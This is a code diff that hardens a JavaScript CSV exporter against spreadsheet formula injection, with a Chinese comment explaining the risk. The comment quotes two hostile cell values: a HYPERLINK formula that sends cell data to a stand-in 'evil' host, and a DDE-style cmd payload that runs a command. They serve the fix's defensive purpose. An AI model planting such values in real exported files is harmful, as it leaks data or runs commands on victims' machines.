@@ -24,7 +24,8 @@ const CSV_SCHEMA = {
        當公式求值。成員自填的姓名/公司/標語等欄位可經表單進來,若有人填
        =HYPERLINK("https://evil/?x="&A1) 或 =cmd|'/c calc'!A1,匯出的 CSV 一被打開就外洩或執行。
        前綴一個單引號讓試算表視為純文字。這一份同時被 build-roster.mjs 與後台匯出共用,改一處補兩路。 */
-    if(/^[=+\-@\t\r]/.test(v)) v = "'" + v;
+    // 試算表可能會先去掉開頭空白，換行、全形符號也一併保護。
+    if(/^[\t\n\r]|^[\s\u200b\uFEFF]*[=+\-@＝＋－＠]/u.test(v)) v = "'" + v;
     return /[",\n\r]/.test(v) ? '"' + v.replace(/"/g, '""') + '"' : v;
   },
 };
